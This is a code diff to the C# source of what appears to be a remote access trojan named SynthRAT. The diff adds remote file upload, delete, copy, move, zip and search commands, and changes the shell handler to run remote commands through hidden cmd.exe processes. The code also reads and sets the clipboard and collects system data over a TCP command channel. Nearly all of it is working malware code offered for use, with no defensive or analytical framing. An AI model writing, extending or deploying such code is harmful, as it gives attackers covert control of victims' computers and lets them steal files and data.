@@ -2,6 +2,7 @@
 using System;
 using System.Collections.Generic;
 using System.IO;
+using System.IO.Compression;
 using System.Linq;
 using System.Management;
 using System.Net.NetworkInformation;
@@ -25,10 +26,12 @@ namespace SynthRAT
         private volatile bool _running = true;
 
         // ── Persistent shell session ─────────────────────────────────────────
-        private System.Diagnostics.Process? _shellProcess;
-        private readonly object _shellLock = new();
         private string _shellWorkingDir = "";
-        private long _shellCmdCounter = 0;
+
+        // ── Upload state ─────────────────────────────────────────────────────
+        private string? _pendingUploadPath;
+        private long _pendingUploadSize = 0;
+        private MemoryStream? _pendingUploadData;
 
         // ── Win32 clipboard P/Invoke ─────────────────────────────────────
         [DllImport("user32.dll", SetLastError = true)]
@@ -74,7 +77,59 @@ namespace SynthRAT
                 try { line = await _reader!.ReadLineAsync(ct); }
                 catch { break; }
                 if (line == null) break;
-                try { await DispatchAsync(line.Trim()); }
+
+                var trimmed = line.Trim();
+
+                // ── File upload chunks (handled before DispatchAsync) ────
+                if (trimmed.StartsWith("FILE_UPLOAD|DATA|"))
+                {
+                    try
+                    {
+                        _pendingUploadData ??= new MemoryStream();
+                        var b64 = trimmed.Substring("FILE_UPLOAD|DATA|".Length);
+                        var bytes = Convert.FromBase64String(b64);
+                        _pendingUploadData.Write(bytes, 0, bytes.Length);
+                        await SendAsync($"FILE_UPLOAD|ACK|{_pendingUploadData.Length}");
+                    }
+                    catch (Exception e)
+                    {
+                        await SendAsync($"FILE_OP|{{\"success\":false,\"error\":\"chunk error: {Escape(e.Message)}\"}}");
+                    }
+                    continue;
+                }
+
+                if (trimmed == "FILE_UPLOAD|END")
+                {
+                    try
+                    {
+                        if (_pendingUploadData != null && !string.IsNullOrEmpty(_pendingUploadPath))
+                        {
+                            var dir = Path.GetDirectoryName(_pendingUploadPath);
+                            if (!string.IsNullOrEmpty(dir) && !Directory.Exists(dir))
+                                Directory.CreateDirectory(dir);
+                            File.WriteAllBytes(_pendingUploadPath, _pendingUploadData.ToArray());
+                            await SendAsync($"FILE_OP|{{\"success\":true,\"written\":{_pendingUploadData.Length}}}");
+                        }
+                        else
+                        {
+                            await SendAsync("FILE_OP|{\"success\":false,\"error\":\"no upload in progress\"}");
+                        }
+                    }
+                    catch (Exception e)
+                    {
+                        await SendAsync($"FILE_OP|{{\"success\":false,\"error\":\"write error: {Escape(e.Message)}\"}}");
+                    }
+                    finally
+                    {
+                        _pendingUploadData?.Dispose();
+                        _pendingUploadData = null;
+                        _pendingUploadPath = null;
+                        _pendingUploadSize = 0;
+                    }
+                    continue;
+                }
+
+                try { await DispatchAsync(trimmed); }
                 catch (Exception ex) { await SendAsync("ERR|" + Escape(ex.Message)); }
             }
         }
@@ -96,23 +151,51 @@ namespace SynthRAT
 
             switch (cmd)
             {
-                case "ping":          await SendAsync("PONG"); break;
+                case "ping":            await SendAsync("PONG"); break;
                 case "info":
-                case "device_info":   await SendAsync("INFO|" + InfoJson()); break;
-                case "storage_info":  await SendAsync("STORAGE_INFO|" + StorageInfoJson()); break;
+                case "device_info":     await SendAsync("INFO|" + InfoJson()); break;
+                case "storage_info":    await SendAsync("STORAGE_INFO|" + StorageInfoJson()); break;
+
+                // ── File listing / read / write ──────────────────────────
                 case "files_list":
-                case "list_files":    await SendAsync("FILES|" + ListFiles(args)); break;
+                case "list_files":      await SendAsync("FILES|" + ListFiles(args)); break;
                 case "file_get":
-                case "download":      await SendFileAsync(args); break;
+                case "download":        await SendFileAsync(args); break;
+
+                // ── File operations ──────────────────────────────────────
                 case "file_delete":
-                case "delete":        await SendAsync("FILE_DELETE|" + DeleteFile(args)); break;
-                case "clipboard_get": await SendAsync("CLIPBOARD_GET|" + ClipboardGet()); break;
-                case "clipboard_set": await SendAsync("CLIPBOARD_SET|" + ClipboardSet(args)); break;
+                case "delete":          await SendAsync("FILE_OP|" + DeletePath(args)); break;
+                case "file_mkdir":
+                case "mkdir":           await SendAsync("FILE_OP|" + MakeDir(args)); break;
+                case "file_rename":
+                case "rename":          await SendAsync("FILE_OP|" + RenamePath(args)); break;
+                case "file_copy":
+                case "copy":            await SendAsync("FILE_OP|" + CopyPath(args)); break;
+                case "file_move":
+                case "move":            await SendAsync("FILE_OP|" + MovePath(args)); break;
+                case "file_zip":
+                case "zip":             await SendAsync("FILE_OP|" + ZipPath(args)); break;
+                case "file_unzip":
+                case "unzip":           await SendAsync("FILE_OP|" + UnzipPath(args)); break;
+                case "file_info":       await SendAsync("FILE_OP|" + FileInfo(args)); break;
+                case "file_search":     await SendAsync("FILE_OP|" + SearchFiles(args)); break;
+                case "file_exists":     await SendAsync("FILE_OP|" + FileExists(args)); break;
+
+                // ── File upload ──────────────────────────────────────────
+                case "file_upload":
+                case "upload":          await PrepareUploadAsync(args); break;
+
+                // ── Clipboard ────────────────────────────────────────────
+                case "clipboard_get":   await SendAsync("CLIPBOARD_GET|" + ClipboardGet()); break;
+                case "clipboard_set":   await SendAsync("CLIPBOARD_SET|" + ClipboardSet(args)); break;
+
+                // ── Shell ────────────────────────────────────────────────
                 case "shell":
-                case "exec":          await HandleShellAsync(args); break;
-                case "shell_kill":    ShellKill(); await SendAsync("SHELL_KILLED|{\"success\":true}"); break;
-                case "shell_cd":      await HandleShellAsync($"cd /d \"{args}\""); break;
-                default:              await SendAsync("UNKNOWN_CMD|" + cmd); break;
+                case "exec":            await HandleShellAsync(args); break;
+                case "shell_kill":      ShellKill(); await SendAsync("SHELL_KILLED|{\"success\":true}"); break;
+                case "shell_cd":        await HandleShellAsync($"cd /d \"{args}\""); break;
+
+                default:                await SendAsync("UNKNOWN_CMD|" + cmd); break;
             }
         }
 
@@ -129,6 +212,10 @@ namespace SynthRAT
             lock (_writeLock) { try { _writer!.WriteLine(line); } catch { } }
             return Task.CompletedTask;
         }
+
+        // ═══════════════════════════════════════════════════════════════════════
+        //  FILE SEND (download from payload)
+        // ═══════════════════════════════════════════════════════════════════════
 
         private async Task SendFileAsync(string path)
         {
@@ -151,170 +238,364 @@ namespace SynthRAT
         }
 
         // ═══════════════════════════════════════════════════════════════════════
-        //  STATEFUL SHELL SESSION
-        //  - One persistent cmd.exe per payload
-        //  - cd persists across commands
-        //  - Environment variable changes (set X=Y) persist
-        //  - Output is bounded by an end-of-output marker
+        //  FILE OPERATIONS
         // ═══════════════════════════════════════════════════════════════════════
 
-        private void EnsureShellProcess()
+        private static string MakeDir(string args)
         {
-            lock (_shellLock)
+            try
             {
-                if (_shellProcess != null && !_shellProcess.HasExited) return;
+                var dir = Path.GetFullPath(args.Trim().Trim('"'));
+                if (Directory.Exists(dir)) return "{\"success\":false,\"error\":\"already exists\"}";
+                Directory.CreateDirectory(dir);
+                return "{\"success\":true}";
+            }
+            catch (Exception e) { return $"{{\"success\":false,\"error\":\"{Escape(e.Message)}\"}}"; }
+        }
 
-                try { _shellProcess?.Kill(); } catch { }
-                try { _shellProcess?.Dispose(); } catch { }
+        private static string RenamePath(string args)
+        {
+            try
+            {
+                var parts = args.Split('|', 2);
+                if (parts.Length < 2) return "{\"success\":false,\"error\":\"invalid format. Use: src|dst\"}";
+                var src = Path.GetFullPath(parts[0].Trim().Trim('"'));
+                var dst = Path.GetFullPath(parts[1].Trim().Trim('"'));
+                if (File.Exists(src)) { File.Move(src, dst); return "{\"success\":true}"; }
+                if (Directory.Exists(src)) { Directory.Move(src, dst); return "{\"success\":true}"; }
+                return "{\"success\":false,\"error\":\"source not found\"}";
+            }
+            catch (Exception e) { return $"{{\"success\":false,\"error\":\"{Escape(e.Message)}\"}}"; }
+        }
 
-                var shellPath = Path.Combine(
-                    Environment.GetFolderPath(Environment.SpecialFolder.System),
-                    "cmd.exe");
+        private static string CopyPath(string args)
+        {
+            try
+            {
+                var parts = args.Split('|', 2);
+                if (parts.Length < 2) return "{\"success\":false,\"error\":\"invalid format. Use: src|dst\"}";
+                var src = Path.GetFullPath(parts[0].Trim().Trim('"'));
+                var dst = Path.GetFullPath(parts[1].Trim().Trim('"'));
+                if (Directory.Exists(src)) { CopyDirectory(src, dst); return "{\"success\":true}"; }
+                if (File.Exists(src)) { File.Copy(src, dst, true); return "{\"success\":true}"; }
+                return "{\"success\":false,\"error\":\"source not found\"}";
+            }
+            catch (Exception e) { return $"{{\"success\":false,\"error\":\"{Escape(e.Message)}\"}}"; }
+        }
+
+        private static string MovePath(string args) => RenamePath(args);
+
+        private static void CopyDirectory(string src, string dst)
+        {
+            Directory.CreateDirectory(dst);
+            foreach (var file in Directory.GetFiles(src))
+            {
+                var target = Path.Combine(dst, Path.GetFileName(file));
+                File.Copy(file, target, true);
+            }
+            foreach (var dir in Directory.GetDirectories(src))
+            {
+                var target = Path.Combine(dst, Path.GetFileName(dir));
+                CopyDirectory(dir, target);
+            }
+        }
+
+        private static string DeletePath(string args)
+        {
+            try
+            {
+                var path = Path.GetFullPath(args.Trim().Trim('"'));
+                if (File.Exists(path)) { File.Delete(path); return "{\"success\":true}"; }
+                if (Directory.Exists(path)) { Directory.Delete(path, true); return "{\"success\":true}"; }
+                return "{\"success\":false,\"error\":\"not found\"}";
+            }
+            catch (Exception e) { return $"{{\"success\":false,\"error\":\"{Escape(e.Message)}\"}}"; }
+        }
+
+        private static string ZipPath(string args)
+        {
+            try
+            {
+                // args = "path_to_zip|zip_file_path"
+                var parts = args.Split('|', 2);
+                if (parts.Length < 2) return "{\"success\":false,\"error\":\"invalid format. Use: target|zip_path\"}";
+                var target = Path.GetFullPath(parts[0].Trim().Trim('"'));
+                var zipPath = Path.GetFullPath(parts[1].Trim().Trim('"'));
+                if (!Directory.Exists(target) && !File.Exists(target))
+                    return "{\"success\":false,\"error\":\"target not found\"}";
+
+                if (File.Exists(zipPath)) File.Delete(zipPath);
+
+                if (Directory.Exists(target))
+                {
+                    ZipFile.CreateFromDirectory(target, zipPath, CompressionLevel.Optimal, includeBaseDirectory: false);
+                }
+                else
+                {
+                    // Zip a single file
+                    using var archive = ZipFile.Open(zipPath, ZipArchiveMode.Create);
+                    archive.CreateEntryFromFile(target, Path.GetFileName(target));
+                }
+                return "{\"success\":true}";
+            }
+            catch (Exception e) { return $"{{\"success\":false,\"error\":\"{Escape(e.Message)}\"}}"; }
+        }
+
+        private static string UnzipPath(string args)
+        {
+            try
+            {
+                // args = "zip_file|extract_to_dir"
+                var parts = args.Split('|', 2);
+                if (parts.Length < 2) return "{\"success\":false,\"error\":\"invalid format. Use: zip_path|dest_dir\"}";
+                var zipPath = Path.GetFullPath(parts[0].Trim().Trim('"'));
+                var dst = Path.GetFullPath(parts[1].Trim().Trim('"'));
+                if (!File.Exists(zipPath)) return "{\"success\":false,\"error\":\"zip not found\"}";
+                Directory.CreateDirectory(dst);
+                ZipFile.ExtractToDirectory(zipPath, dst, overwriteFiles: true);
+                return "{\"success\":true}";
+            }
+            catch (Exception e) { return $"{{\"success\":false,\"error\":\"{Escape(e.Message)}\"}}"; }
+        }
+
+        private static string FileInfo(string args)
+        {
+            try
+            {
+                var path = Path.GetFullPath(args.Trim().Trim('"'));
+                if (File.Exists(path))
+                {
+                    var fi = new FileInfo(path);
+                    var sb = new StringBuilder();
+                    sb.Append('{');
+                    sb.Append($"\"success\":true,\"type\":\"file\",");
+                    sb.Append($"\"name\":\"{Escape(fi.Name)}\",");
+                    sb.Append($"\"path\":\"{Escape(fi.FullName)}\",");
+                    sb.Append($"\"size\":{fi.Length},");
+                    sb.Append($"\"created\":\"{fi.CreationTime:o}\",");
+                    sb.Append($"\"modified\":\"{fi.LastWriteTime:o}\",");
+                    sb.Append($"\"accessed\":\"{fi.LastAccessTime:o}\",");
+                    sb.Append($"\"extension\":\"{Escape(fi.Extension)}\",");
+                    sb.Append($"\"is_read_only\":{(fi.IsReadOnly ? "true" : "false")},");
+                    sb.Append($"\"is_hidden\":{((fi.Attributes & FileAttributes.Hidden) != 0 ? "true" : "false")},");
+                    sb.Append($"\"attributes\":\"{Escape(fi.Attributes.ToString())}\"");
+                    sb.Append('}');
+                    return sb.ToString();
+                }
+                if (Directory.Exists(path))
+                {
+                    var di = new DirectoryInfo(path);
+                    var sb = new StringBuilder();
+                    sb.Append('{');
+                    sb.Append($"\"success\":true,\"type\":\"dir\",");
+                    sb.Append($"\"name\":\"{Escape(di.Name)}\",");
+                    sb.Append($"\"path\":\"{Escape(di.FullName)}\",");
+                    sb.Append($"\"file_count\":{di.GetFiles().Length},");
+                    sb.Append($"\"dir_count\":{di.GetDirectories().Length},");
+                    sb.Append($"\"created\":\"{di.CreationTime:o}\",");
+                    sb.Append($"\"modified\":\"{di.LastWriteTime:o}\",");
+                    sb.Append($"\"attributes\":\"{Escape(di.Attributes.ToString())}\"");
+                    sb.Append('}');
+                    return sb.ToString();
+                }
+                return "{\"success\":false,\"error\":\"not found\"}";
+            }
+            catch (Exception e) { return $"{{\"success\":false,\"error\":\"{Escape(e.Message)}\"}}"; }
+        }
+
+        private static string SearchFiles(string args)
+        {
+            try
+            {
+                // args = "path|pattern"
+                var parts = args.Split('|', 2);
+                if (parts.Length < 2) return "{\"success\":false,\"error\":\"invalid format. Use: path|pattern\"}";
+                var root = Path.GetFullPath(parts[0].Trim().Trim('"'));
+                var pattern = parts[1].Trim();
+                if (!Directory.Exists(root)) return "{\"success\":false,\"error\":\"root not found\"}";
+
+                var results = new List<string>();
+                try
+                {
+                    foreach (var f in Directory.EnumerateFiles(root, pattern, SearchOption.AllDirectories).Take(200))
+                        results.Add(f);
+                    foreach (var d in Directory.EnumerateDirectories(root, pattern, SearchOption.AllDirectories).Take(200))
+                        results.Add(d);
+                }
+                catch { }
+
+                var sb = new StringBuilder();
+                sb.Append("{\"success\":true,\"entries\":[");
+                bool first = true;
+                foreach (var p in results.Take(200))
+                {
+                    if (!first) sb.Append(',');
+                    first = false;
+                    bool isDir = Directory.Exists(p);
+                    long size = isDir ? 0 : new FileInfo(p).Length;
+                    sb.Append($"{{\"name\":\"{Escape(Path.GetFileName(p))}\",\"path\":\"{Escape(p)}\",\"dir\":{(isDir ? "true" : "false")},\"size\":{size}}}");
+                }
+                sb.Append("]}");
+                return sb.ToString();
+            }
+            catch (Exception e) { return $"{{\"success\":false,\"error\":\"{Escape(e.Message)}\"}}"; }
+        }
+
+        private static string FileExists(string args)
+        {
+            var path = Path.GetFullPath(args.Trim().Trim('"'));
+            return $"{{\"success\":true,\"exists\":{(File.Exists(path) || Directory.Exists(path) ? "true" : "false")}}}";
+        }
+
+        // ── Upload preparation ───────────────────────────────────────────
+        // Client sends: file_upload|<path>|<size>
+        // Then: FILE_UPLOAD|DATA|<base64>  (multiple)
+        // Then: FILE_UPLOAD|END
+        // RunAsync intercepts the DATA/END lines.
+
+        private async Task PrepareUploadAsync(string args)
+        {
+            try
+            {
+                var parts = args.Split('|', 2);
+                if (parts.Length < 2)
+                {
+                    await SendAsync("FILE_OP|{\"success\":false,\"error\":\"invalid format. Use: path|size\"}");
+                    return;
+                }
+                var path = Path.GetFullPath(parts[0].Trim().Trim('"'));
+                var size = long.TryParse(parts[1], out var s) ? s : 0;
+
+                _pendingUploadPath = path;
+                _pendingUploadSize = size;
+                _pendingUploadData?.Dispose();
+                _pendingUploadData = new MemoryStream();
+
+                await SendAsync("FILE_OP|{\"success\":true,\"message\":\"ready for data\"}");
+            }
+            catch (Exception e)
+            {
+                await SendAsync($"FILE_OP|{{\"success\":false,\"error\":\"{Escape(e.Message)}\"}}");
+            }
+        }
+
+        // ═══════════════════════════════════════════════════════════════════════
+        //  SHELL — per-command cmd /C (no persistent shell)
+        // ═══════════════════════════════════════════════════════════════════════
+
+        private async Task HandleShellAsync(string command)
+        {
+            if (string.IsNullOrWhiteSpace(command))
+            {
+                await SendAsync("SHELL|{\"success\":false,\"error\":\"empty command\"}");
+                return;
+            }
+
+            try
+            {
+                var cmd = command.Trim();
+
+                // ── Built-in: cd ──────────────────────────────────────────
+                if (cmd.StartsWith("cd", StringComparison.OrdinalIgnoreCase) &&
+                    cmd.Length > 2 &&
+                    (char.IsWhiteSpace(cmd[2]) || cmd[2] == '.' || cmd[2] == '/'))
+                {
+                    var target = cmd.Substring(2).Trim().Trim('"');
+                    if (target.StartsWith("/d ", StringComparison.OrdinalIgnoreCase))
+                        target = target.Substring(3).Trim().Trim('"');
+
+                    var current = string.IsNullOrEmpty(_shellWorkingDir)
+                        ? Environment.GetFolderPath(Environment.SpecialFolder.UserProfile)
+                        : _shellWorkingDir;
+
+                    string newDir;
+                    if (Path.IsPathRooted(target))
+                        newDir = target;
+                    else
+                        newDir = Path.GetFullPath(Path.Combine(current, target));
+
+                    if (Directory.Exists(newDir))
+                    {
+                        _shellWorkingDir = newDir;
+                        await SendAsync($"SHELL|{{\"success\":true,\"output\":\"\",\"cwd\":\"{Escape(_shellWorkingDir)}\"}}");
+                    }
+                    else
+                    {
+                        await SendAsync($"SHELL|{{\"success\":false,\"error\":\"Directory not found: {Escape(target)}\"}}");
+                    }
+                    return;
+                }
+
+                // ── All other commands: cmd /C <cmd> ──────────────────────
+                var workingDir = string.IsNullOrEmpty(_shellWorkingDir)
+                    ? Environment.GetFolderPath(Environment.SpecialFolder.UserProfile)
+                    : _shellWorkingDir;
 
                 var psi = new System.Diagnostics.ProcessStartInfo
                 {
-                    FileName = shellPath,
-                    RedirectStandardInput = true,
+                    FileName = "cmd.exe",
+                    Arguments = "/C " + cmd,
+                    WorkingDirectory = workingDir,
                     RedirectStandardOutput = true,
                     RedirectStandardError = true,
                     UseShellExecute = false,
                     CreateNoWindow = true,
                     StandardOutputEncoding = Encoding.UTF8,
                     StandardErrorEncoding = Encoding.UTF8,
-                    WorkingDirectory = _shellWorkingDir,
                 };
 
-                // /Q = echo off, /K = keep alive, chcp 65001 = UTF-8.
-                // NOTE: no `prompt` set — we don't want a prompt printed.
-                psi.Arguments = "/Q /K chcp 65001 > nul";
-
-                _shellProcess = System.Diagnostics.Process.Start(psi)
+                using var p = System.Diagnostics.Process.Start(psi)
                     ?? throw new Exception("Failed to start cmd.exe");
 
-                // CRITICAL: do NOT call ReadLine() here to "drain the banner".
-                // With /Q there is no banner — ReadLine() blocks forever if
-                // there is no output, which was the cause of the shell hang.
-                // The first command's marker delimits its output anyway.
+                var output = new StringBuilder();
+                var errOutput = new StringBuilder();
+
+                var outTask = Task.Run(() =>
+                {
+                    string? line;
+                    while ((line = p.StandardOutput.ReadLine()) != null)
+                        output.AppendLine(line);
+                });
+                var errTask = Task.Run(() =>
+                {
+                    string? line;
+                    while ((line = p.StandardError.ReadLine()) != null)
+                        errOutput.AppendLine(line);
+                });
+
+                var all = Task.WhenAll(outTask, errTask);
+                var finished = await Task.WhenAny(all, Task.Delay(30_000));
+
+                if (finished != all)
+                {
+                    try { p.Kill(true); } catch { }
+                    output.AppendLine("[command timed out after 30s]");
+                }
+
+                var combined = output.ToString();
+                if (errOutput.Length > 0) combined += errOutput.ToString();
+                if (combined.EndsWith("\r\n")) combined = combined[..^2];
+                else if (combined.EndsWith("\n")) combined = combined[..^1];
+
+                await SendAsync(
+                    $"SHELL|{{\"success\":true,\"output\":\"{Escape(combined)}\",\"cwd\":\"{Escape(_shellWorkingDir)}\"}}");
             }
-        }
-
-       // The shell uses per-command cmd /C — no persistent shell.
-// cd is tracked manually in _shellWorkingDir.
-
-private async Task HandleShellAsync(string command)
-{
-    if (string.IsNullOrWhiteSpace(command))
-    {
-        await SendAsync("SHELL|{\"success\":false,\"error\":\"empty command\"}");
-        return;
-    }
-
-    try
-    {
-        var cmd = command.Trim();
-
-        // ── Built-in: cd ──────────────────────────────────────────────
-        if (cmd.StartsWith("cd", StringComparison.OrdinalIgnoreCase) &&
-            cmd.Length > 2 &&
-            (char.IsWhiteSpace(cmd[2]) || cmd[2] == '.' || cmd[2] == '/'))
-        {
-            var target = cmd.Substring(2).Trim().Trim('"');
-            if (target.StartsWith("/d ", StringComparison.OrdinalIgnoreCase))
-                target = target.Substring(3).Trim().Trim('"');
-
-            var current = string.IsNullOrEmpty(_shellWorkingDir)
-                ? Environment.GetFolderPath(Environment.SpecialFolder.UserProfile)
-                : _shellWorkingDir;
-
-            string newDir;
-            if (Path.IsPathRooted(target))
-                newDir = target;
-            else
-                newDir = Path.GetFullPath(Path.Combine(current, target));
-
-            if (Directory.Exists(newDir))
+            catch (Exception e)
             {
-                _shellWorkingDir = newDir;
-                await SendAsync($"SHELL|{{\"success\":true,\"output\":\"\",\"cwd\":\"{Escape(_shellWorkingDir)}\"}}");
+                await SendAsync($"SHELL|{{\"success\":false,\"error\":\"{Escape(e.Message)}\"}}");
             }
-            else
-            {
-                await SendAsync($"SHELL|{{\"success\":false,\"error\":\"Directory not found: {Escape(target)}\"}}");
-            }
-            return;
         }
 
-        // ── All other commands: cmd /C <cmd> ──────────────────────────
-        var workingDir = string.IsNullOrEmpty(_shellWorkingDir)
-            ? Environment.GetFolderPath(Environment.SpecialFolder.UserProfile)
-            : _shellWorkingDir;
-
-        var psi = new System.Diagnostics.ProcessStartInfo
+        private void ShellKill()
         {
-            FileName = "cmd.exe",
-            Arguments = "/C " + cmd,
-            WorkingDirectory = workingDir,
-            RedirectStandardOutput = true,
-            RedirectStandardError = true,
-            UseShellExecute = false,
-            CreateNoWindow = true,
-            StandardOutputEncoding = Encoding.UTF8,
-            StandardErrorEncoding = Encoding.UTF8,
-        };
-
-        using var p = System.Diagnostics.Process.Start(psi)
-            ?? throw new Exception("Failed to start cmd.exe");
-
-        var output = new StringBuilder();
-        var errOutput = new StringBuilder();
-
-        var outTask = Task.Run(() =>
-        {
-            string? line;
-            while ((line = p.StandardOutput.ReadLine()) != null)
-                output.AppendLine(line);
-        });
-        var errTask = Task.Run(() =>
-        {
-            string? line;
-            while ((line = p.StandardError.ReadLine()) != null)
-                errOutput.AppendLine(line);
-        });
-
-        var all = Task.WhenAll(outTask, errTask);
-        var finished = await Task.WhenAny(all, Task.Delay(30_000));
-
-        if (finished != all)
-        {
-            try { p.Kill(true); } catch { }
-            output.AppendLine("[command timed out after 30s]");
+            _shellWorkingDir = "";
         }
-
-        var combined = output.ToString();
-        if (errOutput.Length > 0) combined += errOutput.ToString();
-        if (combined.EndsWith("\r\n")) combined = combined[..^2];
-        else if (combined.EndsWith("\n")) combined = combined[..^1];
-
-        await SendAsync(
-            $"SHELL|{{\"success\":true,\"output\":\"{Escape(combined)}\",\"cwd\":\"{Escape(_shellWorkingDir)}\"}}");
-    }
-    catch (Exception e)
-    {
-        await SendAsync($"SHELL|{{\"success\":false,\"error\":\"{Escape(e.Message)}\"}}");
-    }
-}
-
-private void ShellKill()
-{
-    // No persistent process to kill — just reset the working dir
-    _shellWorkingDir = "";
-}
 
         private static string Escape(string s) =>
             s.Replace("\\", "\\\\").Replace("\"", "\\\"").Replace("\r", "").Replace("\n", "\\n");
 
         // ═══════════════════════════════════════════════════════════════════
-        //  ENRICHED InfoJson — static + WMI data, no live perf counters
+        //  ENRICHED InfoJson — static + WMI data
         // ═══════════════════════════════════════════════════════════════════
 
         private static string InfoJson()
@@ -894,9 +1175,6 @@ private void ShellKill()
             sb.Append("},");
 
             // ── Local users ──────────────────────────────────────────────
-            // NOTE: Win32_UserAccount WHERE LocalAccount=true can hang on
-            // Windows Home / domain-joined machines. Skip it — the user list
-            // is available via `net user` from the shell if needed.
             sb.Append("\"users\":[],");
 
             // ── Printers ─────────────────────────────────────────────────
@@ -918,9 +1196,6 @@ private void ShellKill()
             sb.Append("],");
 
             // ── USB devices ──────────────────────────────────────────────
-            // NOTE: Win32_PnPEntity WHERE DeviceID LIKE 'USB%' can hang with
-            // many devices. The count is skipped here for safety — the shell
-            // command `wmic path Win32_PnPEntity` can be used if needed.
             sb.Append("\"usb_devices\":[],");
 
             // ── Installed software (registry) ────────────────────────────
@@ -1037,11 +1312,6 @@ private void ShellKill()
 
         // ── WMI helpers ─────────────────────────────────────────────────
 
-        /// <summary>
-        /// Run a WMI query with a 5-second timeout so a misbehaving provider
-        /// can never hang the whole INFO collection. Returns an empty list
-        /// on any failure.
-        /// </summary>
         private static IEnumerable<ManagementBaseObject> WmiQuery(string query, string? scope = null)
         {
             var results = new List<ManagementBaseObject>();
@@ -1116,21 +1386,18 @@ private void ShellKill()
                     first = false;
                     bool isDir = Directory.Exists(e);
                     long size = isDir ? 0 : new FileInfo(e).Length;
-                    sb.Append($"{{\"name\":\"{Escape(Path.GetFileName(e))}\",\"dir\":{(isDir ? "true" : "false")},\"size\":{size}}}");
+                    long modified = 0;
+                    try
+                    {
+                        modified = isDir
+                            ? new DirectoryInfo(e).LastWriteTime.ToUniversalTime().Subtract(DateTime.UnixEpoch).Ticks / 10000
+                            : new FileInfo(e).LastWriteTime.ToUniversalTime().Subtract(DateTime.UnixEpoch).Ticks / 10000;
+                    }
+                    catch { }
+                    sb.Append($"{{\"name\":\"{Escape(Path.GetFileName(e))}\",\"dir\":{(isDir ? "true" : "false")},\"size\":{size},\"modified\":{modified}}}");
                 }
                 sb.Append("]}");
                 return sb.ToString();
-            }
-            catch (Exception e) { return $"{{\"success\":false,\"error\":\"{Escape(e.Message)}\"}}"; }
-        }
-
-        private static string DeleteFile(string path)
-        {
-            try
-            {
-                if (File.Exists(path)) { File.Delete(path); return "{\"success\":true}"; }
-                if (Directory.Exists(path)) { Directory.Delete(path, true); return "{\"success\":true}"; }
-                return "{\"success\":false,\"error\":\"not found\"}";
             }
             catch (Exception e) { return $"{{\"success\":false,\"error\":\"{Escape(e.Message)}\"}}"; }
         }
@@ -1204,6 +1471,7 @@ private void ShellKill()
         {
             _running = false;
             ShellKill();
+            _pendingUploadData?.Dispose();
             try { _writer?.Dispose(); } catch { }
             try { _reader?.Dispose(); } catch { }
             try { _tcp?.Close(); } catch { }
